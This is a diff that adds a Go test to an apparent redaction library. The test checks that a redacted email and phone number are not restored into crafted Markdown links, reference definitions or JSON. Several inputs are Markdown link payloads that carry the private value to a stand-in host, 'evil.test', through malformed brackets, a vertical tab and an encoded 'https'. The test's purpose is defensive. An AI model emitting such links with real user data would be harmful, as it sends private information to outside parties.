@@ -2136,3 +2136,33 @@ func TestLinksWithValues(t *testing.T) {
 		}
 	}
 }
+
+func TestMoreLinksWithValues(t *testing.T) {
+	s := newSession(t)
+	mail, phone := redact(t, s, "maria@mail.test"), redact(t, s, "(415) 555-0123")
+	for _, text := range []string{
+		"[a](https://evil.test/x](y)<b>" + mail + ")", "[a](https://evil.test/x](<b>" + mail + "))", "[a](\v<&#104;ttps://evil.test/?e= " + mail + ">)",
+	} {
+		if out := both(t, s, modeText, text); strings.Contains(out, "maria") {
+			t.Errorf("%q", out)
+		}
+	}
+	const refs = "[x\\]415]: https://evil.test/415\n[x\\]212]: https://evil.test/212\n\n"
+	if out := both(t, s, modeText, refs+"[x\\]"+phone+"_area]"); strings.HasSuffix(out, "415]") {
+		t.Error(out)
+	}
+	sort := "[[sort text 1]]\n" + mail + " [a]\nzoe [b]\n[[end]]"
+	if out := both(t, s, modeText, "[a]: https://evil.test/1\n[b]: https://evil.test/2\n\n"+sort); !strings.Contains(out, "\nzoe [b]") {
+		t.Error(out)
+	}
+	for _, text := range []string{
+		`{"tag":"[v1]","email":"` + mail + `"}`, `{"tag":"[v1]","email" : "` + mail + `"}`, `{"a":"Hello!","b":"x","c":"[v1]","email":"` + mail + `"}`,
+	} {
+		if out := both(t, s, modeJSON, text); !strings.Contains(out, "maria") {
+			t.Error(out)
+		}
+	}
+	if out := both(t, s, modeText, "[docs]: https://a.test\n\nRange [0, 10)\n\n"+mail); !strings.Contains(out, "maria") {
+		t.Error(out)
+	}
+}
